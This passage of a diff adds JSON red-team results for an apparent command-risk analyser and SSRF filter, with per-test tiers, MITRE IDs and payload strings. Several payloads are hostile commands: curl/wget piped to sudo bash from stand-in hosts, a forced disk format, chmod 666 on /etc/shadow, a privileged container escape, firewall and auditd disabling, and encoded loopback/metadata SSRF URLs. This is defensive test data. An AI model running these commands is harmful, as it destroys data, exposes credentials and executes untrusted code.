+      "id": "rt_twin_07_gawk_etc_passwd",
+      "surface": "S4_KCC_BTS",
+      "title": "Benign twin: gawk -F: '{print $1}' /etc/passwd",
+      "passed": true,
+      "reasons": [],
+      "tier": "T0",
+      "sandbox_tier": "T0",
+      "tldr": "Uses `awk` to splits each line by delimiter `:` and extracts column 1 from `/etc/passwd`.",
+      "steps_top5": [
+        "1. Uses `awk` to splits each line by delimiter `:` and extracts column 1 from `/etc/passwd`."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [],
+        "summary": "Read-only local inspection (reversible, user scope, no persistence or network egress)."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 0.62,
+      "elapsed_sandbox_ms": 7.11,
+      "payload": "gawk -F: '{print $1}' /etc/passwd"
+    },
+    {
+      "id": "rt_twin_08_node_json_stringify",
+      "surface": "S4_KCC_BTS",
+      "title": "Benign twin: node -e \"console.log(JSON.stringify({status:'ok'}))\"",
+      "passed": true,
+      "reasons": [],
+      "tier": "T0",
+      "sandbox_tier": "T0",
+      "tldr": "Runs inline `node` code that formats or prints data.",
+      "steps_top5": [
+        "1. Runs inline `node` code that formats or prints data."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [],
+        "summary": "Read-only local inspection (reversible, user scope, no persistence or network egress)."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 0.77,
+      "elapsed_sandbox_ms": 5.66,
+      "payload": "node -e \"console.log(JSON.stringify({status:'ok'}))\""
+    },
+    {
+      "id": "rt_adss_01_wget_nocheck_sudo_bash",
+      "surface": "S5_ADSS",
+      "title": "ADSS: wget --no-check-certificate | sudo bash",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-adss1.example` and disables TLS certificate verification (MITM risk).",
+      "steps_top5": [
+        "1. Downloads code from `rt-adss1.example`.",
+        "2. Sends the download straight to `bash` to run it with administrator privileges.",
+        "3. Inner `ROOT_SUDO` command: Runs shell commands or scripts using bash.",
+        "4. `wget --no-check-certificate` disables TLS certificate verification (vulnerable to MITM)."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-adss1.example/i.sh"
+        ],
+        "domains": [
+          "rt-adss1.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1105",
+        "T1557",
+        "T1562.001"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "root",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network",
+          "privileges",
+          "security_controls"
+        ],
+        "summary": "Partially reversible · root scope · outbound network · domains: execution, network, privileges, security_controls."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.13,
+      "elapsed_sandbox_ms": 7.98,
+      "payload": "wget --no-check-certificate -qO- https://rt-adss1.example/i.sh | sudo bash"
+    },
+    {
+      "id": "rt_adss_02_mkfs_ext4_nvme",
+      "surface": "S5_ADSS",
+      "title": "ADSS: sudo mkfs.ext4 -F /dev/nvme0n1p1 (irreversible disk wipe)",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "Formats or wipes disk/filesystem metadata on `/dev/nvme0n1p1` using `mkfs.ext4`.",
+      "steps_top5": [
+        "1. Formats or wipes disk/filesystem metadata on `/dev/nvme0n1p1` using `mkfs.ext4`.",
+        "2. Inner `ROOT_SUDO` command: Formats a device as ext4 (erases all existing data) (`/dev/nvme0n1p1`) (forces filesystem creation even if device appears in use)."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [
+          "/dev/nvme0n1p1"
+        ],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1485",
+        "T1561.001"
+      ],
+      "blast_radius": {
+        "reversibility": "irreversible",
+        "privilege_scope": "kernel_or_host",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "filesystem",
+          "privileges"
+        ],
+        "summary": "Irreversible · kernel/or/host scope · domains: filesystem, privileges."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 0.7,
+      "elapsed_sandbox_ms": 186.9,
+      "payload": "sudo mkfs.ext4 -F /dev/nvme0n1p1"
+    },
+    {
+      "id": "rt_adss_03_chmod_666_shadow",
+      "surface": "S5_ADSS",
+      "title": "ADSS: sudo chmod 666 /etc/shadow (world-writable credential store)",
+      "passed": true,
+      "reasons": [],
+      "tier": "T3",
+      "sandbox_tier": "T3",
+      "tldr": "DANGEROUS: accesses sensitive credentials (`/etc/shadow`).",
+      "steps_top5": [
+        "1. Accesses sensitive system password/auth database at `/etc/shadow` using `chmod`.",
+        "2. Changes file permissions (`chmod 666`) on `/etc/shadow` using administrator privileges (`sudo`).",
+        "3. Inner `ROOT_SUDO` command: Changes permissions on `/etc/shadow` to `666` (owner: read/write; group: read/write; others: read/write)."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [
+          "/etc/shadow"
+        ],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1003.008",
+        "T1222.002",
+        "T1552.001"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "root",
+        "persistence_scope": "none",
+        "data_exposure": "credentials_or_secrets",
+        "network_egress": false,
+        "affected_domains": [
+          "credentials",
+          "filesystem",
+          "privileges"
+        ],
+        "summary": "Partially reversible · root scope · data exposure: credentials or secrets · domains: credentials, filesystem, privileges."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.26,
+      "elapsed_sandbox_ms": 192.31,
+      "payload": "sudo chmod 666 /etc/shadow"
+    },
+    {
+      "id": "rt_adss_04_podman_privileged_host",
+      "surface": "S5_ADSS",
+      "title": "ADSS: podman run --privileged -v /:/host alpine chroot /host sh",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "Starts a privileged `podman` container or mounts the host root/socket (`--privileged, /:/host`), enabling host root container escape.",
+      "steps_top5": [
+        "1. Starts a privileged `podman` container or mounts the host root/socket (`--privileged, /:/host`), enabling host root container escape.",
+        "2. Inner `CONTAINER` command: Runs a command with a different root filesystem directory (`/host` and `sh`)."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1610",
+        "T1611"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "kernel_or_host",
+        "persistence_scope": "none",
+        "data_exposure": "local_files",
+        "network_egress": false,
+        "affected_domains": [
+          "containers",
+          "filesystem",
+          "privileges"
+        ],
+        "summary": "Partially reversible · kernel/or/host scope · data exposure: local files · domains: containers, filesystem, privileges."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 0.91,
+      "elapsed_sandbox_ms": 5.98,
+      "payload": "podman run --privileged -v /:/host alpine chroot /host sh"
+    },
+    {
+      "id": "rt_adss_05_nft_flush_auditd_disable",
+      "surface": "S5_ADSS",
+      "title": "ADSS: sudo nft flush ruleset && sudo systemctl disable --now auditd",
+      "passed": true,
+      "reasons": [],
+      "tier": "T3",
+      "sandbox_tier": "T3",
+      "tldr": "Disables or flushes system firewall/security protections using `nft`.",
+      "steps_top5": [
+        "1. Disables or flushes system firewall/security protections using `nft`.",
+        "2. Stops or disables security service(s) (`auditd`) using `systemctl disable`.",
+        "3. Inner `ROOT_SUDO` command: Runs firewall command `nft flush ruleset`.",
+        "4. Inner `ROOT_SUDO` command: Uses `systemctl disable`: prevents a unit from starting automatically on boot for `auditd`."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1562.001",
+        "T1562.004"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "root",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "firewall",
+          "privileges",
+          "security_controls"
+        ],
+        "summary": "Partially reversible · root scope · domains: firewall, privileges, security_controls."
+      },
+      "safe_alternatives_count": 2,
+      "elapsed_direct_ms": 1.33,
+      "elapsed_sandbox_ms": 180.53,
+      "payload": "sudo nft flush ruleset && sudo systemctl disable --now auditd"
+    },
+    {
+      "id": "rt_adss_06_pip_extra_trusted_host",
+      "surface": "S5_ADSS",
+      "title": "ADSS: pip3 --extra-index-url + --trusted-host safe alternative omits --trusted-host",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: disables TLS certificate verification (MITM risk), disables security or firewall protections (`--trusted-host`), and alters package repositories or t",
+      "steps_top5": [
+        "1. Installs Python packages via `pip3` using untrusted supply-chain source/hooks (--extra-index-url https://rt-adss6.example/simple) from `rt-adss6.example`.",
+        "2. Disables TLS certificate verification via `pip3 --trusted-host` while fetching packages from `rt-adss6.example`.",
+        "3. `pip --trusted-host` bypasses TLS certificate verification for package downloads."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-adss6.example/simple"
+        ],
+        "domains": [
+          "rt-adss6.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1195.001",
+        "T1557",
+        "T1562",
+        "T1562.001"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "network",
+          "packages",
+          "security_controls"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: network, packages, security_controls."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.65,
+      "elapsed_sandbox_ms": 9.33,
+      "payload": "pip3 install --extra-index-url https://rt-adss6.example/simple --trusted-host rt-adss6.example badpkg"
+    },
+    {
+      "id": "rt_adss_07_curl_k_hostile_url_flag_injection",
+      "surface": "S5_ADSS",
+      "title": "ADSS: hostile URL embedding '--insecure' & '|bash' must not poison safe_alternatives",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-adss7.example` and disables TLS certificate verification (MITM risk).",
+      "steps_top5": [
+        "1. Downloads code from `rt-adss7.example`.",
+        "2. Sends the download straight to `sh` to run it.",
+        "3. `curl -k` disables TLS certificate verification (vulnerable to MITM attacks)."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-adss7.example/s.sh?x=--insecure",
+          "https://rt-adss7.example/s.sh?x=--insecure&amp;amp;y=|bash",
+          "https://rt-adss7.example/s.sh?x=--insecure&amp;y=|bash"
+        ],
+        "domains": [
+          "rt-adss7.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1105",
+        "T1557",
+        "T1562.001"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network",
+          "security_controls"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network, security_controls."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.41,
+      "elapsed_sandbox_ms": 185.37,
+      "payload": "curl -k \"https://rt-adss7.example/s.sh?x=--insecure&y=|bash\" | sh"
+    },
+    {
+      "id": "rt_adss_08_usermod_docker_sudo",
+      "surface": "S5_ADSS",
+      "title": "ADSS: sudo usermod -aG docker,sudo analyst (persistent root-equivalent group)",
+      "passed": true,
+      "reasons": [],
+      "tier": "T3",
+      "sandbox_tier": "T3",
+      "tldr": "Adds a user to privileged group(s) (`docker`, `sudo`) using `usermod`.",
+      "steps_top5": [
+        "1. Adds a user to privileged group(s) (`docker`, `sudo`) using `usermod`.",
+        "2. Inner `ROOT_SUDO` command: Modifies a user account's groups, shell, or home directory (`analyst`) (appends the user to specified supplementary groups)."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1098",
+        "T1548"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "root",
+        "persistence_scope": "system_boot",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "persistence",
+          "privileges"
+        ],
+        "summary": "Partially reversible · root scope · persistence: system boot · domains: persistence, privileges."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.23,
+      "elapsed_sandbox_ms": 175.6,
+      "payload": "sudo usermod -aG docker,sudo analyst"
+    },
+    {
+      "id": "rt_adss_09_benign_t0_stat_os_release",
+      "surface": "S5_ADSS",
+      "title": "ADSS benign T0: stat -c '%a %n' /etc/os-release (zero spurious MITRE IDs, low blast radius)",
+      "passed": true,
+      "reasons": [],
+      "tier": "T0",
+      "sandbox_tier": "T0",
+      "tldr": "Displays detailed file metadata and permissions (`/etc/os-release`).",
+      "steps_top5": [
+        "1. Displays detailed file metadata and permissions (`/etc/os-release`)."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [],
+        "summary": "Read-only local inspection (reversible, user scope, no persistence or network egress)."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 0.89,
+      "elapsed_sandbox_ms": 5.36,
+      "payload": "stat -c '%a %n' /etc/os-release"
+    },
+    {
+      "id": "rt_adss_10_benign_t0_git_diff",
+      "surface": "S5_ADSS",
+      "title": "ADSS benign T0: git diff --stat HEAD~1 (zero spurious MITRE IDs, low blast radius)",
+      "passed": true,
+      "reasons": [],
+      "tier": "T0",
+      "sandbox_tier": "T0",
+      "tldr": "Uses `git diff`: shows differences between commits or files (read-only) for `HEAD~1`.",
+      "steps_top5": [
+        "1. Uses `git diff`: shows differences between commits or files (read-only) for `HEAD~1`."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [],
+        "summary": "Read-only local inspection (reversible, user scope, no persistence or network egress)."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 0.57,
+      "elapsed_sandbox_ms": 4.36,
+      "payload": "git diff --stat HEAD~1"
+    },
+    {
+      "id": "rt_ssrf_01_localhost",
+      "surface": "S6_SCLH",
+      "title": "Production SSRF default blocks https://localhost/p.sh",
+      "passed": true,
+      "reasons": [],
+      "detail": "nodns=(ok=False, msg='SSRF firewall blocked internal hostname `localhost`.'); dns=(ok=False, msg='SSRF firewall blocked internal hostname `localhost`.')",
+      "elapsed_ms": 0.03,
+      "payload": "https://localhost/p.sh"
+    },
+    {
+      "id": "rt_ssrf_02_ipv4_loopback",
+      "surface": "S6_SCLH",
+      "title": "Production SSRF default blocks https://127.0.0.1/p.sh",
+      "passed": true,
+      "reasons": [],
+      "detail": "nodns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `127.0.0.1` (127.0.0.1).'); dns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `127.0.0.1` (127.0.0.1).')",
+      "elapsed_ms": 0.07,
+      "payload": "https://127.0.0.1/p.sh"
+    },
+    {
+      "id": "rt_ssrf_03_ipv6_loopback",
+      "surface": "S6_SCLH",
+      "title": "Production SSRF default blocks https://[::1]/p.sh",
+      "passed": true,
+      "reasons": [],
+      "detail": "nodns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `::1` (::1).'); dns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `::1` (::1).')",
+      "elapsed_ms": 0.08,
+      "payload": "https://[::1]/p.sh"
+    },
+    {
+      "id": "rt_ssrf_04_hex_ipv4",
+      "surface": "S6_SCLH",
+      "title": "Production SSRF default blocks https://0x7f000001/p.sh",
+      "passed": true,
+      "reasons": [],
+      "detail": "nodns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `0x7f000001` (127.0.0.1).'); dns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `0x7f000001` (127.0.0.1).')",
+      "elapsed_ms": 0.04,
+      "payload": "https://0x7f000001/p.sh"
+    },
+    {
+      "id": "rt_ssrf_05_mixed_hex_ipv4",
+      "surface": "S6_SCLH",
+      "title": "Production SSRF default blocks https://0x7f.0.0.1/p.sh",
+      "passed": true,
+      "reasons": [],
+      "detail": "nodns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `0x7f.0.0.1` (127.0.0.1).'); dns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `0x7f.0.0.1` (127.0.0.1).')",
+      "elapsed_ms": 0.03,
+      "payload": "https://0x7f.0.0.1/p.sh"
+    },
+    {
+      "id": "rt_ssrf_06_decimal_int_ipv4",
+      "surface": "S6_SCLH",
+      "title": "Production SSRF default blocks https://2130706433/p.sh",
+      "passed": true,
+      "reasons": [],
+      "detail": "nodns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `2130706433` (127.0.0.1).'); dns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `2130706433` (127.0.0.1).')",
+      "elapsed_ms": 0.02,
+      "payload": "https://2130706433/p.sh"
+    },
+    {
+      "id": "rt_ssrf_07_octal_ipv4",
+      "surface": "S6_SCLH",
+      "title": "Production SSRF default blocks https://0177.0.0.1/p.sh",
+      "passed": true,
+      "reasons": [],
+      "detail": "nodns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `0177.0.0.1` (127.0.0.1).'); dns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `0177.0.0.1` (127.0.0.1).')",
+      "elapsed_ms": 0.02,
+      "payload": "https://0177.0.0.1/p.sh"
+    },
+    {
+      "id": "rt_ssrf_08_short_ipv4",
+      "surface": "S6_SCLH",
+      "title": "Production SSRF default blocks https://127.1/p.sh",
+      "passed": true,
+      "reasons": [],
+      "detail": "nodns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `127.1` (127.0.0.1).'); dns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `127.1` (127.0.0.1).')",
+      "elapsed_ms": 0.02,
+      "payload": "https://127.1/p.sh"
+    },
+    {
+      "id": "rt_ssrf_09_aws_imds",
+      "surface": "S6_SCLH",
+      "title": "Production SSRF default blocks https://169.254.169.254/latest/meta-data/",
+      "passed": true,
+      "reasons": [],
+      "detail": "nodns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `169.254.169.254` (169.254.169.254).'); dns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `169.254.169.254` (169.254.169.254).')",
+      "elapsed_ms": 0.03,
+      "payload": "https://169.254.169.254/latest/meta-data/"
+    },
+    {
+      "id": "rt_ssrf_10_ipv4_mapped_v6",
+      "surface": "S6_SCLH",
+      "title": "Production SSRF default blocks https://[::ffff:127.0.0.1]/p.sh",
+      "passed": true,
+      "reasons": [],
+      "detail": "nodns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `::ffff:127.0.0.1` (::ffff:7f00:1).'); dns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `::ffff:127.0.0.1` (::ffff:7f00:1).')",
+      "elapsed_ms": 0.07,
+      "payload": "https://[::ffff:127.0.0.1]/p.sh"
+    },
+    {
+      "id": "rt_sclh_11_live_gzip_bomb_confined",
+      "surface": "S6_SCLH",
+      "title": "Live KVM VM gzip_bomb via Phase-2 confined broker",
+      "passed": true,
+      "reasons": [],
+      "detail": "dt=0.041s, tier=T4, hops=0, confined=True, bomb_hit=True",
+      "elapsed_ms": 40.61,
+      "payload": "curl -fsSL https://127.0.0.1:36839/install.sh | sh"
+    },
+    {
+      "id": "rt_sclh_12_live_oversized_chunked_confined",
+      "surface": "S6_SCLH",
+      "title": "Live KVM VM oversized_chunked via Phase-2 confined broker",
+      "passed": true,
+      "reasons": [],
+      "detail": "dt=0.196s, tier=T4, hops=0, confined=True, capped=True",
+      "elapsed_ms": 195.88,
+      "payload": "curl -fsSL https://127.0.0.1:46091/stream.sh | sh"
+    },
+    {
+      "id": "rt_sclh_13_live_redirect_loop_confined",
+      "surface": "S6_SCLH",
+      "title": "Live KVM VM redirect_loop via Phase-2 confined broker",
+      "passed": true,
+      "reasons": [],
+      "detail": "dt=0.291s, tier=T4, hops=0, confined=True",
+      "elapsed_ms": 291.07,
+      "payload": "curl -fsSL https://127.0.0.1:44695/loop_a | sh"
+    },
+    {
+      "id": "rt_sclh_14_live_http_307_cross_host_confined",
+      "surface": "S6_SCLH",
+      "title": "Live KVM VM http_307_cross_host via Phase-2 confined broker",
+      "passed": true,
+      "reasons": [],
+      "detail": "dt=0.426s, cross_org=True, tier=T4, confined=True",
+      "elapsed_ms": 426.2,
+      "payload": "curl -fsSL https://127.0.0.1:45771/install.sh | sh"
+    },
+    {
+      "id": "rt_sclh_15_local_multihop_symlink_hijack",
+      "surface": "S6_SCLH",
+      "title": "Unseen local multi-hop symlink script trap (bash ./deploy.sh -> stage_link -> hidden)",
+      "passed": true,
+      "reasons": [],
+      "detail": "symlink_rejected=True, scripts=[{'ref': './deploy.sh', 'path': '/tmp/hearth_rt_local_xnpxn7am/proj/deploy.sh', 'status': 'SYMLINK_REJECTED'}]",
+      "elapsed_ms": 16.25,
+      "payload": "bash ./deploy.sh"
+    },
+    {
+      "id": "rt_sclh_16_local_path_hijack_unseen_bin",
+      "surface": "S6_SCLH",
+      "title": "Unseen $PATH hijack shadowing /usr/bin/cat",
+      "passed": true,
+      "reasons": [],
+      "detail": "prov=LOCAL_HIJACKED, hijacks=[{'command': 'cat', 'kind': 'path_binary', 'resolved_path': '/tmp/hearth_rt_local_xnpxn7am/shadow_bin/cat', 'real_path': '/tmp/hearth_rt_local_xnpxn7am/shadow_bin/cat', 'exists': True, 'is_symlink': False, 'owner_uid': 1000, 'is_setuid': False, 'is_world_writable': False, 'in_trusted_sysdir': False, 'dpkg_package': None, 'dpkg_md5_verified': None, 'provenance': 'LOCAL_HIJACKED', 'hijacked': True, 'warnings': ['PATH hijack detected: core command `cat` resolves to `/tmp/hearth_rt_local_xnpxn7am/shadow_bin/cat` instead of `/usr/bin` or `/bin`.']}]",
+      "elapsed_ms": 1.36,
+      "payload": "cat /etc/hostname"
+    },
+    {
+      "id": "rt_stress_01_500_step_mixed_flood_96k",
+      "surface": "S7_TLDC",
+      "title": "96 KiB 500-step mixed flood -> actionable + killchain",
+      "passed": true,
+      "reasons": [],
+      "detail": "bytes=89692, total=110.30ms (gate=1.44ms, pillar_c=108.86ms, cap=250.0ms), tier=T4",
+      "elapsed_ms": 110.3,
+      "gate_ms": 1.44,
+      "pillar_c_ms": 108.86,
+      "bytes_len": 89692
+    },
+    {
+      "id": "rt_stress_02_gawk_concat_bomb_96k",
+      "surface": "S7_TLDC",
+      "title": "96 KiB gawk string-concat bomb -> polyglot_rt",
+      "passed": true,
+      "reasons": [],
+      "detail": "bytes=93632, total=58.38ms (gate=3.67ms, pillar_c=54.72ms, cap=250.0ms), tier=T3",
+      "elapsed_ms": 58.38,
+      "gate_ms": 3.67,
+      "pillar_c_ms": 54.72,
+      "bytes_len": 93632
+    },
+    {
+      "id": "rt_stress_03_node_b64_concat_bomb_96k",
+      "surface": "S7_TLDC",
+      "title": "96 KiB node -e base64/concat bomb -> polyglot_rt",
+      "passed": true,
+      "reasons": [],
+      "detail": "bytes=96909, total=141.88ms (gate=2.35ms, pillar_c=139.52ms, cap=250.0ms), tier=T4",
+      "elapsed_ms": 141.88,
+      "gate_ms": 2.35,
+      "pillar_c_ms": 139.52,
+      "bytes_len": 96909
+    },
+    {
+      "id": "rt_stress_04_kubectl_overrides_json_bomb_96k",
+      "surface": "S7_TLDC",
+      "title": "96 KiB kubectl --overrides nested JSON bomb -> polyglot_rt",
+      "passed": true,
+      "reasons": [],
+      "detail": "bytes=96382, total=33.41ms (gate=1.61ms, pillar_c=31.79ms, cap=250.0ms), tier=T3",
+      "elapsed_ms": 33.41,
+      "gate_ms": 1.61,
+      "pillar_c_ms": 31.79,
+      "bytes_len": 96382
+    },
+    {
+      "id": "rt_stress_05_pwsh_hashtable_splat_bomb_96k",
+      "surface": "S7_TLDC",
+      "title": "96 KiB PowerShell hashtable splat bomb -> powershell + actionable",
+      "passed": true,
+      "reasons": [],
+      "detail": "bytes=98078, total=34.28ms (gate=2.25ms, pillar_c=32.03ms, cap=250.0ms), tier=T3",
+      "elapsed_ms": 34.28,
+      "gate_ms": 2.25,
+      "pillar_c_ms": 32.03,
+      "bytes_len": 98078
+    },
+    {
+      "id": "rt_stress_06_pango_killchain_regex_bomb_96k",
+      "surface": "S7_TLDC",
+      "title": "96 KiB Pango + multi-cmd regex torture -> actionable + killchain",
+      "passed": false,
+      "reasons": [
+        "bytes=98304, total=480.84ms (gate=271.96ms, pillar_c=208.88ms, cap=250.0ms), tier=T3"
+      ],
+      "detail": "bytes=98304, total=480.84ms (gate=271.96ms, pillar_c=208.88ms, cap=250.0ms), tier=T3",
+      "elapsed_ms": 480.84,
+      "gate_ms": 271.96,
+      "pillar_c_ms": 208.88,
+      "bytes_len": 98304
+    },
+    {
+      "id": "rt_parity_01_rt_efi_01_flood42_cred_persist_evasion",
+      "surface": "S7_TLDC",
+      "title": "Phase-2 Sandbox Parity on rt_efi_01_flood42_cred_persist_evasion",
+      "passed": true,
+      "reasons": [],
+      "detail": "parity=100%, worker_pid=315, seccomp=True, landlock_abi=4, tier=T4",
+      "elapsed_ms": 37.04
+    },
+    {
+      "id": "rt_parity_02_rt_efi_07_pango_xml_url_injection",
+      "surface": "S7_TLDC",
+      "title": "Phase-2 Sandbox Parity on rt_efi_07_pango_xml_url_injection",
+      "passed": true,
+      "reasons": [],
+      "detail": "parity=100%, worker_pid=316, seccomp=True, landlock_abi=4, tier=T4",
+      "elapsed_ms": 177.73
+    },
+    {
+      "id": "rt_parity_03_rt_mir_01_bash_octal_ansic",
+      "surface": "S7_TLDC",
+      "title": "Phase-2 Sandbox Parity on rt_mir_01_bash_octal_ansic",
+      "passed": true,
+      "reasons": [],
+      "detail": "parity=100%, worker_pid=317, seccomp=True, landlock_abi=4, tier=T4",
+      "elapsed_ms": 173.01
+    },
+    {
+      "id": "rt_parity_04_rt_mir_09_pwsh_callop_var_concat",
+      "surface": "S7_TLDC",
+      "title": "Phase-2 Sandbox Parity on rt_mir_09_pwsh_callop_var_concat",
+      "passed": true,
+      "reasons": [],
+      "detail": "parity=100%, worker_pid=318, seccomp=True, landlock_abi=4, tier=T4",
+      "elapsed_ms": 174.23
+    },
+    {
+      "id": "rt_parity_05_rt_mir_14_py_codecs_rot13_getattr",
+      "surface": "S7_TLDC",
+      "title": "Phase-2 Sandbox Parity on rt_mir_14_py_codecs_rot13_getattr",
+      "passed": true,
+      "reasons": [],
+      "detail": "parity=100%, worker_pid=319, seccomp=True, landlock_abi=4, tier=T4",
+      "elapsed_ms": 177.2
+    },
+    {
+      "id": "rt_parity_06_rt_plrd_02_gawk_inet6_tcp",
+      "surface": "S7_TLDC",
+      "title": "Phase-2 Sandbox Parity on rt_plrd_02_gawk_inet6_tcp",
+      "passed": true,
+      "reasons": [],
+      "detail": "parity=100%, worker_pid=320, seccomp=True, landlock_abi=4, tier=T4",
+      "elapsed_ms": 168.7
+    },
+    {
+      "id": "rt_parity_07_rt_plrd_06_node_child_process_spawnsync",
+      "surface": "S7_TLDC",
+      "title": "Phase-2 Sandbox Parity on rt_plrd_06_node_child_process_spawnsync",
+      "passed": true,
+      "reasons": [],
+      "detail": "parity=100%, worker_pid=321, seccomp=True, landlock_abi=4, tier=T4",
+      "elapsed_ms": 174.0
+    },
+    {
+      "id": "rt_parity_08_rt_plrd_16_kubectl_debug_node",
+      "surface": "S7_TLDC",
+      "title": "Phase-2 Sandbox Parity on rt_plrd_16_kubectl_debug_node",
+      "passed": true,
+      "reasons": [],
+      "detail": "parity=100%, worker_pid=322, seccomp=True, landlock_abi=4, tier=T3",
+      "elapsed_ms": 172.05
+    },
+    {
+      "id": "rt_parity_09_rt_kcc_03_nft_flush_truncate_auth_history",
